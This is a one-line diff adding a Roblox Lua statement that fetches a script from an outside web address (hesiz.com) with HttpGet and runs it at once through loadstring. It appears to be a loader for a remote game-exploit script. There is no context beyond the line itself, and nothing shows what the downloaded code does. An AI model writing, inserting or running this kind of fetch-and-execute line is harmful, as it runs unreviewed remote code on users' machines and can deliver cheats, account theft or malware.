@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://hesiz.com/api/2m3Vlft8/raw"))()
